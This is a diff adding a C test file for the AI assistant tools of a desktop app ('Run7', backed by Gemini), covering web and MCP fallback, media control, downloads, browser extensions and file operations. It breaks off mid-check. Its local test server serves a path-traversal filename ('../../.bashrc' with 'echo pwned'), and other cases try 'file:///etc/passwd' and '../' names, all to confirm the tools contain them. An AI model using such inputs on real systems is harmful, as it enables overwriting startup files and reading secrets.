@@ -1,0 +1,1037 @@
+// SPDX-License-Identifier: MIT
+// Test of Gemini's tools (src/tools.c) without a window: a handler of its own
+// answers the cards as each case says. It works in a home folder of its own
+// under /tmp, and installs or uninstalls nothing: the software cases only ask
+// pacman questions it refuses. Build with cmake -DRUN7_TESTS=ON.
+
+#include "../src/tools.h"
+#include "../src/json.h"
+
+#include <gio/gio.h>
+#include <glib/gstdio.h>
+#include <math.h>
+#include <stdio.h>
+#include <string.h>
+
+typedef enum
+{
+    NO_CARD,  // the tool must not ask
+    ALLOW,
+    CANCEL,
+} Answer;
+
+static struct
+{
+    GMainLoop *loop;
+    JsonObject *result;
+    bool asked;
+    DangerLevel level;
+    char *title, *warning, *detail;
+    Answer answer;
+    GString *activities;
+    GString *sources;   // "S title url" and "Q query url" lines
+    GString *research;  // "search|page what [url] · via · ok|why" lines
+} t;
+
+// The web, as gemini.c would reach it: the reply set for the next question
+static struct
+{
+    int asked;
+    WebKind kind;
+    char *prompt;
+    WebOutcome outcome;
+    const char *body;
+    gint64 retry_at;
+} web;
+
+typedef struct
+{
+    WebReply reply;
+    void *data;
+} Pending;
+
+static gboolean web_reply_later(gpointer data)
+{
+    Pending *p = data;
+    WebAnswer answer = { web.outcome, web.outcome == WEB_OK ? web.body : NULL, web.outcome == WEB_OK ? NULL : "refused", web.retry_at };
+    p->reply(&answer, p->data);
+    g_free(p);
+    return G_SOURCE_REMOVE;
+}
+
+static void fake_web(WebKind kind, const char *prompt, WebReply reply, void *data)
+{
+    web.asked++;
+    web.kind = kind;
+    g_free(web.prompt);
+    web.prompt = g_strdup(prompt);
+    Pending *p = g_new(Pending, 1);
+    p->reply = reply;
+    p->data = data;
+    g_idle_add(web_reply_later, p);
+}
+
+static void web_replies(WebOutcome outcome, const char *body, gint64 retry_at)
+{
+    web.outcome = outcome;
+    web.body = body;
+    web.retry_at = retry_at;
+}
+
+static int failed, total;
+
+static void check(bool ok, const char *what)
+{
+    total++;
+    if (!ok)
+    {
+        failed++;
+        printf("FAIL %s\n", what);
+    }
+}
+
+static void on_activity(const char *text, const char *icon, void *data)
+{
+    g_string_append_printf(t.activities, "%s\n", text);
+}
+
+static gboolean answer_later(gpointer data)
+{
+    tools_answer(t.answer == ALLOW);
+    return G_SOURCE_REMOVE;
+}
+
+static void on_ask(DangerLevel level, const char *title, const char *warning, const char *detail, void *data)
+{
+    t.asked = true;
+    t.level = level;
+    t.title = g_strdup(title);
+    t.warning = g_strdup(warning ? warning : "");
+    t.detail = g_strdup(detail ? detail : "");
+    if (t.answer == NO_CARD)
+        printf("  unexpected card: %s %s | %s\n", title, detail, warning ? warning : "");
+    g_idle_add(answer_later, NULL);
+}
+
+static bool on_run(const Result *r, void *data)
+{
+    return true;
+}
+
+static void on_source(const char *title, const char *query, const char *url, void *data)
+{
+    g_string_append_printf(t.sources, "%s %s %s\n", query ? "Q" : "S", query ? query : title, url);
+}
+
+static void on_research(const char *what, const char *url, const char *via, bool page, const char *failed, void *data)
+{
+    g_string_append_printf(t.research, "%s %s%s%s · %s · %s\n", page ? "page" : "search", what, url ? " " : "", url ? url : "", via,
+                           failed ? failed : "ok");
+}
+
+// launch_app's program, as ui.c would start it: here only noted
+static struct
+{
+    int count;
+    char *file, *uris;  // the URIs a line each
+} launched;
+
+static bool on_launch(const char *desktop_file, const char *const *uris, void *data)
+{
+    launched.count++;
+    g_free(launched.file);
+    launched.file = g_strdup(desktop_file);
+    g_free(launched.uris);
+    launched.uris = uris ? g_strjoinv("\n", (char **)uris) : g_strdup("");
+    return true;
+}
+
+static const ToolsHandler Handler = { on_activity, on_ask, on_run, on_source, on_research, on_launch };
+
+static bool declared(const char *name)
+{
+    JsonArray *list = tools_declarations();
+    bool found = false;
+    for (guint i = 0; i < json_array_get_length(list); ++i)
+        found |= strcmp(string_member(object_at(list, i), "name", ""), name) == 0;
+    json_array_unref(list);
+    return found;
+}
+
+static void done(JsonObject *result, void *data)
+{
+    t.result = result;
+    g_main_loop_quit(t.loop);
+}
+
+static gboolean too_long(gpointer data)
+{
+    printf("  the tool never finished\n");
+    g_main_loop_quit(t.loop);
+    return G_SOURCE_REMOVE;
+}
+
+// Runs a tool with JSON arguments, answering a card as told
+static JsonObject *call(const char *name, const char *arguments, Answer answer)
+{
+    g_clear_pointer(&t.result, json_object_unref);
+    g_clear_pointer(&t.title, g_free);
+    g_clear_pointer(&t.warning, g_free);
+    g_clear_pointer(&t.detail, g_free);
+    t.asked = false;
+    t.level = DANGER_NONE;
+    t.answer = answer;
+    g_string_truncate(t.activities, 0);
+    g_string_truncate(t.sources, 0);
+    g_string_truncate(t.research, 0);
+    g_autoptr(JsonParser) parser = json_parser_new();
+    JsonObject *args = parse_object(parser, arguments, -1);
+    tools_execute(name, args, done, NULL);
+    if (!t.result)
+    {
+        guint guard = g_timeout_add_seconds(60, too_long, NULL);
+        g_main_loop_run(t.loop);
+        g_source_remove(guard);
+    }
+    if (answer != NO_CARD && !t.asked)
+        printf("  %s asked nothing\n", name);
+    return t.result;
+}
+
+static bool has_error(JsonObject *o)
+{
+    return o && json_object_has_member(o, "error");
+}
+
+static void prepared(void *data)
+{
+    *(bool *)data = true;
+    g_main_loop_quit(t.loop);
+}
+
+// With tests/mcp-mock.py's server as [MCP mock] (see tests/mcp-test.c):
+// the MCP servers' tools come first, Google's refusal sends Gemini to them,
+// and each call is a step of the question's research
+static void mcp_round_trip(void)
+{
+    bool ready = false;
+    tools_forget();
+    tools_set_web(fake_web);
+    tools_prepare(prepared, &ready);
+    if (!ready)
+        g_main_loop_run(t.loop);
+    check(ready && declared("mock_web_search") && declared("mock_fetch"), "the mock MCP server's tools are offered");
+    g_autofree char *search = tools_web_names(true);
+    g_autofree char *page = tools_web_names(false);
+    check(search && g_str_has_prefix(search, "mock_web_search") && g_str_has_suffix(search, ", web_search"),
+          "the MCP servers' search tools are named before Google's");
+    check(page && g_str_has_prefix(page, "mock_fetch") && g_str_has_suffix(page, ", read_page"), "and their page tools");
+
+    // Google refuses search: Gemini is sent to the MCP servers, the user is not told it cannot search
+    gint64 now = g_get_real_time() / G_USEC_PER_SEC;
+    web_replies(WEB_NOT_ALLOWED, NULL, now + 3600);
+    JsonObject *o = call("web_search", "{\"query\": \"ada lovelace kimdir\"}", NO_CARD);
+    check(has_error(o) && strstr(string_member(o, "error", ""), "Search with mock_web_search") && !t.activities->len,
+          "a refused Google search sends Gemini to the MCP search tools, and tells the user nothing more");
+    check(strcmp(t.research->str, "search ada lovelace kimdir · Google · not in this API key's plan\n") == 0, "the research shows the refusal");
+    g_clear_pointer(&search, g_free);
+    search = tools_web_names(true);
+    check(search && strcmp(search, "mock_web_search") == 0, "Google's search is not offered while it refuses");
+    web_replies(WEB_NOT_ALLOWED, NULL, now + 3600);
+    o = call("read_page", "{\"url\": \"https://example.org/\"}", NO_CARD);
+    check(has_error(o) && strstr(string_member(o, "error", ""), "Read it with mock_fetch") && !t.activities->len,
+          "a refused Google page read sends Gemini to the MCP page tools");
+
+    // A search, a page, a few queries at once (as Parallel sends them), failures
+    o = call("mock_web_search", "{\"query\": \"dolar kaç TL\"}", NO_CARD);
+    check(o && !has_error(o) && strstr(string_member(o, "content", ""), "dolar kaç TL")
+              && strcmp(t.research->str, "search dolar kaç TL · mock (127.0.0.1) · ok\n") == 0,
+          "an MCP search is a step of the research, with the server");
+    check(strstr(t.sources->str, "S A https://a.example.com/") && strstr(t.sources->str, "S B https://b.example.com/"),
+          "what it found goes to the chat as sources");
+    o = call("mock_fetch", "{\"url\": \"https://kde.org/\"}", NO_CARD);
+    check(o && !has_error(o) && strcmp(t.research->str, "page kde.org https://kde.org/ · mock (127.0.0.1) · ok\n") == 0,
+          "an MCP page read is a step with the page's address");
+    o = call("mock_web_search", "{\"objective\": \"who\", \"search_queries\": [\"linus kimdir\", \"\", \"linus torvalds\"]}", NO_CARD);
+    check(o && !has_error(o) && strcmp(t.research->str, "search linus kimdir · linus torvalds · mock (127.0.0.1) · ok\n") == 0,
+          "a search with a few queries shows them all");
+    o = call("mock_web_search", "{\"query\": \"error please\"}", NO_CARD);
+    check(has_error(o) && strstr(string_member(o, "error", ""), "Try another of the web tools: mock_web_search")
+              && strcmp(t.research->str, "search error please · mock (127.0.0.1) · it did not answer\n") == 0,
+          "a failed MCP search is a failed step; Gemini is told to try another tool");
+    o = call("mock_web_search", "{\"query\": \"limit\"}", NO_CARD);
+    check(has_error(o) && strstr(string_member(o, "error", ""), "No other web tool")
+              && strstr(t.research->str, "search limit · mock (127.0.0.1) · it does not answer now"),
+          "a rate limited server rests; with Google refusing too, no search is left");
+}
+
+// A media player of the test's own on a private session bus (MPRIS), with
+// RUN7_MPRIS_MOCK set under dbus-run-session. It answers on a thread and a
+// connection of its own: the media tool asks with blocking calls
+static struct
+{
+    GMutex lock;
+    GCond cond;
+    bool started, ready;
+    GMainLoop *loop;
+    char *last;  // the last method called, with its arguments
+    double volume;
+} mock = { .volume = 0.5 };
+
+static const char MprisXml[] =
+    "<node><interface name='org.mpris.MediaPlayer2'><property name='Identity' type='s' access='read'/></interface>"
+    "<interface name='org.mpris.MediaPlayer2.Player'><method name='Play'/><method name='Pause'/><method name='PlayPause'/>"
+    "<method name='Next'/><method name='Previous'/><method name='Stop'/>"
+    "<method name='Seek'><arg name='Offset' type='x' direction='in'/></method>"
+    "<method name='OpenUri'><arg name='Uri' type='s' direction='in'/></method>"
+    "<property name='PlaybackStatus' type='s' access='read'/><property name='Metadata' type='a{sv}' access='read'/>"
+    "<property name='Position' type='x' access='read'/><property name='Volume' type='d' access='readwrite'/></interface></node>";
+
+static void mock_call(GDBusConnection *bus, const char *sender, const char *path, const char *interface, const char *method,
+                      GVariant *parameters, GDBusMethodInvocation *invocation, gpointer data)
+{
+    g_autofree char *args = g_variant_print(parameters, FALSE);
+    g_mutex_lock(&mock.lock);
+    g_free(mock.last);
+    mock.last = g_strconcat(method, args, NULL);
+    g_mutex_unlock(&mock.lock);
+    g_dbus_method_invocation_return_value(invocation, NULL);
+}
+
+static GVariant *mock_get(GDBusConnection *bus, const char *sender, const char *path, const char *interface, const char *name,
+                          GError **error, gpointer data)
+{
+    if (strcmp(name, "Identity") == 0)
+        return g_variant_new_string("Mock Player");
+    if (strcmp(name, "PlaybackStatus") == 0)
+        return g_variant_new_string("Playing");
+    if (strcmp(name, "Position") == 0)
+        return g_variant_new_int64(42 * G_USEC_PER_SEC);
+    if (strcmp(name, "Volume") == 0)
+        return g_variant_new_double(mock.volume);
+    GVariantBuilder b;
+    g_variant_builder_init(&b, G_VARIANT_TYPE_VARDICT);
+    const char *artists[] = { "Tester", NULL };
+    g_variant_builder_add(&b, "{sv}", "xesam:title", g_variant_new_string("Test Song"));
+    g_variant_builder_add(&b, "{sv}", "xesam:artist", g_variant_new_strv(artists, -1));
+    g_variant_builder_add(&b, "{sv}", "mpris:length", g_variant_new_int64(180 * G_USEC_PER_SEC));
+    return g_variant_builder_end(&b);
+}
+
+static gboolean mock_set(GDBusConnection *bus, const char *sender, const char *path, const char *interface, const char *name,
+                         GVariant *value, GError **error, gpointer data)
+{
+    mock.volume = g_variant_get_double(value);
+    return TRUE;
+}
+
+static gpointer mock_thread(gpointer data)
+{
+    static const GDBusInterfaceVTable Vtable = { mock_call, mock_get, mock_set };
+    GMainContext *context = g_main_context_new();
+    g_main_context_push_thread_default(context);
+    GMainLoop *loop = g_main_loop_new(context, FALSE);
+    g_autofree char *address = g_dbus_address_get_for_bus_sync(G_BUS_TYPE_SESSION, NULL, NULL);
+    GDBusConnection *bus = address ? g_dbus_connection_new_for_address_sync(
+                                         address, G_DBUS_CONNECTION_FLAGS_AUTHENTICATION_CLIENT | G_DBUS_CONNECTION_FLAGS_MESSAGE_BUS_CONNECTION,
+                                         NULL, NULL, NULL)
+                                   : NULL;
+    GDBusNodeInfo *info = g_dbus_node_info_new_for_xml(MprisXml, NULL);
+    guint ids[2] = { 0, 0 };
+    bool ready = false;
+    if (bus)
+    {
+        for (int i = 0; i < 2; ++i)
+            ids[i] = g_dbus_connection_register_object(bus, "/org/mpris/MediaPlayer2", info->interfaces[i], &Vtable, NULL, NULL, NULL);
+        GVariant *reply = g_dbus_connection_call_sync(bus, "org.freedesktop.DBus", "/org/freedesktop/DBus", "org.freedesktop.DBus",
+                                                      "RequestName", g_variant_new("(su)", "org.mpris.MediaPlayer2.run7mock", 4),
+                                                      G_VARIANT_TYPE("(u)"), G_DBUS_CALL_FLAGS_NONE, -1, NULL, NULL);
+        ready = reply != NULL;
+        if (reply)
+            g_variant_unref(reply);
+    }
+    g_mutex_lock(&mock.lock);
+    mock.loop = loop;
+    mock.ready = ready;
+    mock.started = true;
+    g_cond_signal(&mock.cond);
+    g_mutex_unlock(&mock.lock);
+    if (ready)
+        g_main_loop_run(loop);
+    for (int i = 0; i < 2; ++i)
+    {
+        if (ids[i])
+            g_dbus_connection_unregister_object(bus, ids[i]);
+    }
+    if (bus)
+    {
+        g_dbus_connection_close_sync(bus, NULL, NULL);
+        g_object_unref(bus);
+    }
+    g_dbus_node_info_unref(info);
+    g_main_loop_unref(loop);
+    g_main_context_pop_thread_default(context);
+    g_main_context_unref(context);
+    return NULL;
+}
+
+static bool mock_called(const char *prefix)
+{
+    g_mutex_lock(&mock.lock);
+    bool ok = mock.last && g_str_has_prefix(mock.last, prefix);
+    if (!ok)
+        printf("  the player got %s\n", mock.last ? mock.last : "nothing");
+    g_mutex_unlock(&mock.lock);
+    return ok;
+}
+
+static void mpris_round_trip(void)
+{
+    GThread *thread = g_thread_new("mpris-mock", mock_thread, NULL);
+    g_mutex_lock(&mock.lock);
+    while (!mock.started)
+        g_cond_wait(&mock.cond, &mock.lock);
+    bool ready = mock.ready;
+    g_mutex_unlock(&mock.lock);
+    check(ready, "the mock player is on the bus");
+    if (ready)
+    {
+        JsonObject *o = call("media", "{\"action\": \"list\"}", NO_CARD);
+        JsonObject *p = object_at(array_member(o, "players"), 0);
+        check(p && strcmp(string_member(p, "player", ""), "Mock Player") == 0 && strcmp(string_member(p, "title", ""), "Test Song") == 0
+                  && strcmp(string_member(p, "artist", ""), "Tester") == 0 && strcmp(string_member(p, "status", ""), "Playing") == 0
+                  && json_object_get_int_member(p, "position_s") == 42 && json_object_get_int_member(p, "length_s") == 180
+                  && json_object_get_int_member(p, "volume") == 50,
+              "media lists the player and what it plays");
+        o = call("media", "{\"action\": \"pause\"}", NO_CARD);
+        check(o && !has_error(o) && mock_called("Pause") && strstr(t.activities->str, "Paused Mock Player"), "media pauses the player");
+        o = call("media", "{\"action\": \"volume\", \"value\": 30, \"player\": \"mock\"}", NO_CARD);
+        check(o && !has_error(o) && fabs(mock.volume - 0.3) < 1e-9 && strstr(t.activities->str, "Volume of Mock Player set to 30%"),
+              "media sets the volume");
+        o = call("media", "{\"action\": \"seek\", \"value\": -10}", NO_CARD);
+        check(o && !has_error(o) && mock_called("Seek(-10000000"), "media seeks back");
+        o = call("media", "{\"action\": \"open_uri\", \"uri\": \"notes.txt\"}", NO_CARD);
+        check(o && !has_error(o) && mock_called("OpenUri('file:///"), "media opens a file in the player");
+        o = call("media", "{\"action\": \"next\", \"player\": \"zzqqxx\"}", NO_CARD);
+        check(has_error(o) && strstr(string_member(o, "error", ""), "No running player matches"), "a player that is not running is not used");
+    }
+    g_mutex_lock(&mock.lock);
+    GMainLoop *loop = mock.loop;
+    g_mutex_unlock(&mock.lock);
+    if (ready)
+        g_main_loop_quit(loop);
+    g_thread_join(thread);
+    g_clear_pointer(&mock.last, g_free);
+}
+
+static char *at(const char *home, const char *path)
+{
+    return g_build_filename(home, path, NULL);
+}
+
+static void put(const char *home, const char *path, const char *text)
+{
+    g_autofree char *full = at(home, path);
+    g_autofree char *folder = g_path_get_dirname(full);
+    g_mkdir_with_parents(folder, 0700);
+    g_file_set_contents(full, text, -1, NULL);
+}
+
+static bool there(const char *home, const char *path)
+{
+    g_autofree char *full = at(home, path);
+    return g_file_test(full, G_FILE_TEST_EXISTS);
+}
+
+// --- download, from a small web server of the test's own on 127.0.0.1
+
+static gboolean serve(GThreadedSocketService *service, GSocketConnection *connection, GObject *source, gpointer data)
+{
+    GInputStream *in = g_io_stream_get_input_stream(G_IO_STREAM(connection));
+    GOutputStream *out = g_io_stream_get_output_stream(G_IO_STREAM(connection));
+    g_autoptr(GDataInputStream) lines = g_data_input_stream_new(in);
+    g_filter_input_stream_set_close_base_stream(G_FILTER_INPUT_STREAM(lines), FALSE);
+    g_data_input_stream_set_newline_type(lines, G_DATA_STREAM_NEWLINE_TYPE_CR_LF);
+    g_autofree char *request = g_data_input_stream_read_line(lines, NULL, NULL, NULL);
+    for (;;)
+    {
+        g_autofree char *header = g_data_input_stream_read_line(lines, NULL, NULL, NULL);
+        if (!header || !*header)
+            break;
+    }
+    char path[256] = "";
+    if (request)
+        sscanf(request, "GET %255s", path);
+    const char *status = "200 OK", *type = "text/plain", *extra = "", *body = "missing";
+    if (strcmp(path, "/files/report.pdf") == 0)
+        type = "application/pdf", body = "%PDF-1.4 test";
+    else if (strcmp(path, "/named") == 0)
+        extra = "Content-Disposition: attachment; filename*=UTF-8''%C3%B6zet.txt; filename=\"ozet.txt\"\r\n", body = "summary";
+    else if (strcmp(path, "/sneaky") == 0)
+        extra = "Content-Disposition: attachment; filename=\"../../.bashrc\"\r\n", body = "echo pwned";
+    else if (strcmp(path, "/moved") == 0)
+        status = "302 Found", extra = "Location: /files/report.pdf\r\n", body = "";
+    else if (strcmp(path, "/") == 0)
+        type = "text/html", body = "<html></html>";
+    else
+        status = "404 Not Found";
+    g_autofree char *reply = g_strdup_printf("HTTP/1.1 %s\r\nContent-Type: %s\r\nContent-Length: %zu\r\n%sConnection: close\r\n\r\n%s", status,
+                                             type, strlen(body), extra, body);
+    g_output_stream_write_all(out, reply, strlen(reply), NULL, NULL, NULL);
+    return FALSE;
+}
+
+static guint16 start_server(void)
+{
+    GSocketService *service = g_threaded_socket_service_new(4);
+    g_autoptr(GInetAddress) loopback = g_inet_address_new_loopback(G_SOCKET_FAMILY_IPV4);
+    g_autoptr(GSocketAddress) address = g_inet_socket_address_new(loopback, 0);
+    g_autoptr(GSocketAddress) bound = NULL;
+    if (!g_socket_listener_add_address(G_SOCKET_LISTENER(service), address, G_SOCKET_TYPE_STREAM, G_SOCKET_PROTOCOL_TCP, NULL, &bound, NULL))
+        return 0;
+    g_signal_connect(service, "run", G_CALLBACK(serve), NULL);
+    g_socket_service_start(service);
+    return g_inet_socket_address_get_port(G_INET_SOCKET_ADDRESS(bound));
+}
+
+// Run7's own folders a download left in Downloads
+static bool leftovers(const char *folder)
+{
+    GDir *dir = g_dir_open(folder, 0, NULL);
+    const char *name;
+    bool found = false;
+    while (dir && (name = g_dir_read_name(dir)))
+        found |= g_str_has_prefix(name, ".run7-download-");
+    if (dir)
+        g_dir_close(dir);
+    return found;
+}
+
+static JsonObject *download(const char *base, const char *path, const char *file_name)
+{
+    g_autofree char *args = file_name ? g_strdup_printf("{\"url\": \"%s%s\", \"file_name\": \"%s\"}", base, path, file_name)
+                                      : g_strdup_printf("{\"url\": \"%s%s\"}", base, path);
+    return call("download", args, NO_CARD);
+}
+
+static bool holds(const char *folder, const char *name, const char *text)
+{
+    g_autofree char *path = g_build_filename(folder, name, NULL);
+    g_autofree char *content = NULL;
+    return g_file_get_contents(path, &content, NULL, NULL) && strcmp(content, text) == 0;
+}
+
+static void download_round_trip(const char *home)
+{
+    check(declared("download"), "download is offered");
+    guint16 port = start_server();
+    check(port != 0, "the test's web server starts");
+    if (!port)
+        return;
+    g_autofree char *base = g_strdup_printf("http://127.0.0.1:%u", port);
+    g_autofree char *downloads = g_build_filename(home, "Downloads", NULL);
+    // A host on this computer is fine when the user typed the address
+    g_autofree char *said = g_strdup_printf("indir %s/files/report.pdf %s/moved %s/named %s/sneaky %s/ %s/missing", base, base, base, base,
+                                            base, base);
+    tools_user_said(said);
+
+    JsonObject *o = download(base, "/files/report.pdf", NULL);
+    g_autofree char *report = g_build_filename(downloads, "report.pdf", NULL);
+    check(o && !has_error(o) && !t.asked && holds(downloads, "report.pdf", "%PDF-1.4 test")
+              && strcmp(string_member(o, "saved_to", ""), report) == 0 && json_object_get_int_member(o, "bytes") == 13
+              && strcmp(string_member(o, "content_type", ""), "application/pdf") == 0,
+          "download saves into ~/Downloads at once, under the address's name");
+    check(strstr(t.activities->str, "Downloaded ~/Downloads/report.pdf") != NULL, "and says where");
+
+    o = download(base, "/moved", NULL);
+    check(o && !has_error(o) && holds(downloads, "report (2).pdf", "%PDF-1.4 test") && holds(downloads, "report.pdf", "%PDF-1.4 test"),
+          "a redirect is followed, and a name that is taken gets a number: nothing is overwritten");
+    o = download(base, "/named", NULL);
+    check(o && !has_error(o) && holds(downloads, "özet.txt", "summary"), "the server's name, in UTF-8, wins over the address's");
+    o = download(base, "/files/report.pdf", "../rapor");
+    check(o && !has_error(o) && holds(downloads, "rapor.pdf", "%PDF-1.4 test") && !there(home, "rapor.pdf"),
+          "Gemini's name stays in Downloads and takes the file's ending");
+    o = download(base, "/sneaky", NULL);
+    check(o && !has_error(o) && holds(downloads, "bashrc", "echo pwned") && !there(home, ".bashrc"),
+          "a server's name cannot leave Downloads or hide");
+    o = download(base, "/", NULL);
+    check(o && !has_error(o) && holds(downloads, "download.html", "<html></html>"), "a page without a name is download, with its type's ending");
+    o = download(base, "/missing", NULL);
+    check(has_error(o) && strstr(string_member(o, "error", ""), "404") && !t.asked && strstr(t.activities->str, "Could not download"),
+          "a failed download says why");
+    check(!leftovers(downloads), "and no download leaves Run7's folders behind");
+
+    o = call("download", "{\"url\": \"file:///etc/passwd\"}", NO_CARD);
+    check(has_error(o) && !t.asked, "only http and https are downloaded");
+    tools_forget();
+    o = download(base, "/files/report.pdf", NULL);
+    check(has_error(o) && !t.asked && !holds(downloads, "report (3).pdf", "%PDF-1.4 test"),
+          "a host on this computer that the user did not type is refused, without a card");
+}
+
+static bool make_zip(const char *home, const char *zip, const char *const *members)
+{
+    GPtrArray *argv = g_ptr_array_new();
+    g_ptr_array_add(argv, "bsdtar");
+    g_ptr_array_add(argv, "-a");
+    g_ptr_array_add(argv, "-cf");
+    g_ptr_array_add(argv, (char *)zip);
+    for (; *members; ++members)
+        g_ptr_array_add(argv, (char *)*members);
+    g_ptr_array_add(argv, NULL);
+    int status = -1;
+    bool ok = g_spawn_sync(home, (char **)argv->pdata, NULL, G_SPAWN_SEARCH_PATH, NULL, NULL, NULL, NULL, &status, NULL);
+    g_ptr_array_free(argv, TRUE);
+    return ok && g_spawn_check_wait_status(status, NULL);
+}
+
+int main(void)
+{
+    g_autofree char *home = g_dir_make_tmp("run7-tools-XXXXXX", NULL);
+    g_setenv("HOME", home, TRUE);
+    g_unsetenv("XDG_DATA_HOME");
+    g_autofree char *config_dir = at(home, ".config");
+    g_setenv("XDG_CONFIG_HOME", config_dir, TRUE);
+    g_setenv("LC_ALL", "C.UTF-8", TRUE);
+    // A Flatpak app's exported launcher, as Flatpak puts it into XDG_DATA_DIRS
+    g_autofree char *exports = g_build_filename(home, "fp/flatpak/exports/share", NULL);
+    g_autofree char *data_dirs = g_strconcat(exports, ":/usr/local/share:/usr/share", NULL);
+    g_setenv("XDG_DATA_DIRS", data_dirs, TRUE);
+    t.loop = g_main_loop_new(NULL, FALSE);
+    t.activities = g_string_new(NULL);
+    t.sources = g_string_new(NULL);
+    t.research = g_string_new(NULL);
+    tools_init(&Handler, NULL);
+
+    put(home, "notes.txt", "hello\n");
+    put(home, "Documents/report.txt", "report\n");
+    put(home, ".ssh/id_rsa", "PRIVATE\n");
+    put(home, "pack/a.txt", "a\n");
+    put(home, "pack/b.txt", "b\n");
+    put(home, "single.txt", "one\n");
+    // Installed programs of the test's own, before anything reads them
+    put(home, ".local/share/applications/run7-fake-viewer.desktop",
+        "[Desktop Entry]\nType=Application\nName=Fakeview Picture Viewer\nGenericName=Image Viewer\nComment=Shows pictures\n"
+        "Categories=Graphics;Viewer;\nMimeType=image/png;image/jpeg;\nExec=fakeview %U\nIcon=fakeview\n");
+    put(home, ".local/share/applications/run7-fake-tune.desktop",
+        "[Desktop Entry]\nType=Application\nName=Fake Tune\nComment=Plays music\nCategories=AudioVideo;Audio;\n"
+        "MimeType=audio/mpeg;\nExec=faketune %f\n");
+    put(home, ".local/share/applications/run7-fake-term.desktop",
+        "[Desktop Entry]\nType=Application\nName=Fake Terminal\nCategories=System;TerminalEmulator;\nExec=faketerm\n");
+    put(home, ".local/share/applications/run7-fake-py.desktop",
+        "[Desktop Entry]\nType=Application\nName=Fake Python Shell\nExec=python3.13 %f\n");
+    put(home, ".local/share/applications/run7-fake-waterfox.desktop",
+        "[Desktop Entry]\nType=Application\nName=Test Waterfox\nMimeType=x-scheme-handler/https;\nExec=/usr/bin/true %U\n");
+    put(home, ".config/mimeapps.list", "[Default Applications]\nx-scheme-handler/https=run7-fake-waterfox.desktop;\n");
+    put(home, ".waterfox/profiles.ini", "[InstallTest]\nDefault=release\n");
+    put(home, ".waterfox/release/extensions.json",
+        "{\"addons\":[{\"type\":\"extension\",\"defaultLocale\":{\"name\":\"Test Tabs\"},\"version\":\"2.1\",\"active\":true},"
+        "{\"type\":\"extension\",\"defaultLocale\":{\"name\":\"Off\"},\"version\":\"1\",\"active\":false},"
+        "{\"type\":\"extension\",\"defaultLocale\":{\"name\":\"Internal\"},\"hidden\":true}]}");
+    put(home, "fp/flatpak/exports/share/applications/org.run7.FakeFlat.desktop",
+        "[Desktop Entry]\nType=Application\nName=Fake Flat\nExec=flatpak run org.run7.FakeFlat\n");
+    put(home, "run-me.sh", "#!/bin/sh\necho hi\n");
+    g_autofree char *script = at(home, "run-me.sh");
+    g_chmod(script, 0755);
+
+    check(declared("browser"), "browser is offered");
+    JsonObject *o = call("browser", "{\"action\":\"extensions\",\"query\":\"privacy & tabs\"}", NO_CARD);
+    check(o && !has_error(o) && !t.asked && !bool_member(o, "open_requested", true)
+              && strcmp(string_member(o, "store_url", ""), "https://addons.mozilla.org/firefox/search/?q=privacy%20%26%20tabs") == 0,
+          "extension research selects the official store and escapes the query without opening it");
+    tools_forget();
+    o = call("browser", "{\"action\":\"extensions\",\"query\":\"tabs\",\"open\":true}", NO_CARD);
+    check(o && !has_error(o) && !t.asked && bool_member(o, "open_requested", false), "the requested store search opens in the browser");
+    o = call("browser", "{\"action\":\"installed\"}", NO_CARD);
+    JsonArray *installed = array_member(o, "extensions");
+    check(o && !has_error(o) && installed && json_array_get_length(installed) == 2
+              && g_str_equal(string_member(object_at(installed, 0), "name", ""), "Test Tabs")
+              && bool_member(object_at(installed, 0), "active", false)
+              && !bool_member(object_at(installed, 1), "active", true),
+          "browser inventory reports enabled and disabled user extensions");
+
+    check(declared("create_files"), "create_files is offered");
+    put(home, "batch/sa.txt", "keep me");
+    o = call("create_files", "{\"name\":\"sa.txt\",\"count\":52,\"folder\":\"batch\"}", NO_CARD);
+    check(o && !has_error(o) && !t.asked && json_object_get_int_member(o, "created") == 52
+              && json_object_get_int_member(o, "existing_names_skipped") == 1
+              && holds(home, "batch/sa.txt", "keep me") && holds(home, "batch/sa (2).txt", "")
+              && holds(home, "batch/sa (53).txt", "") && !there(home, "batch/sa (54).txt"),
+          "one batch creates exactly 52 files and preserves an existing name");
+    o = call("create_files", "{\"name\":\"invalid.txt\",\"count\":3.5}", NO_CARD);
+    check(has_error(o) && !there(home, "invalid.txt"), "a fractional count makes no files");
+    o = call("create_files", "{\"name\":\"../invalid.txt\",\"folder\":\"batch\"}", NO_CARD);
+    check(has_error(o) && !there(home, "invalid.txt"), "a name cannot escape the destination");
+    o = call("create_files", "{\"name\":\"sa.txt\",\"contents\":\"new note\\n\",\"folder\":\"batch\"}", NO_CARD);
+    check(o && !has_error(o) && holds(home, "batch/sa.txt", "keep me") && holds(home, "batch/sa (54).txt", "new note\n"),
+          "text is written under a new name and the existing file is preserved");
+    o = call("create_files", "{\"name\":\"Notes\",\"kind\":\"folder\",\"count\":2,\"folder\":\"batch\"}", NO_CARD);
+    check(o && !has_error(o) && json_object_get_int_member(o, "created") == 2
+              && there(home, "batch/Notes") && there(home, "batch/Notes (2)"),
+          "the batch tool creates directories");
+
+    put(home, "scan/sub/Özet.PDF", "report");
+    put(home, "scan/large.bin", "The largest test fixture");
+    o = call("find_files", "{\"query\":\"*.pdf\",\"folder\":\"scan\"}", NO_CARD);
+    check(o && !has_error(o) && json_object_get_int_member(o, "matches") == 1
+              && g_str_has_suffix(string_member(object_at(array_member(o, "results"), 0), "path", ""), "/scan/sub/Özet.PDF"),
+          "recursive search finds a case-insensitive glob");
+    o = call("find_files", "{\"mode\":\"largest\",\"folder\":\"scan\"}", NO_CARD);
+    check(o && !has_error(o) && g_str_has_suffix(string_member(object_at(array_member(o, "results"), 0), "path", ""), "/scan/large.bin"),
+          "largest files come first");
+
+    o = call("transfer_files", "{\"action\":\"copy\",\"paths\":[\"pack\"],\"destination\":\"batch\"}", NO_CARD);
+    check(o && !has_error(o) && !t.asked && json_object_get_int_member(o, "transferred") == 1
+              && holds(home, "pack/a.txt", "a\n") && holds(home, "batch/pack/a.txt", "a\n"),
+          "a folder copy preserves the whole tree and its source");
+    o = call("transfer_files", "{\"action\":\"move\",\"paths\":[\"scan/large.bin\"],\"destination\":\"batch\"}", CANCEL);
+    check(has_error(o) && t.asked && there(home, "scan/large.bin") && !there(home, "batch/large.bin"),
+          "declining a move keeps the source");
+    o = call("transfer_files", "{\"action\":\"move\",\"paths\":[\"scan/large.bin\"],\"destination\":\"batch\"}", ALLOW);
+    check(o && !has_error(o) && json_object_get_int_member(o, "transferred") == 1
+              && !there(home, "scan/large.bin") && there(home, "batch/large.bin"),
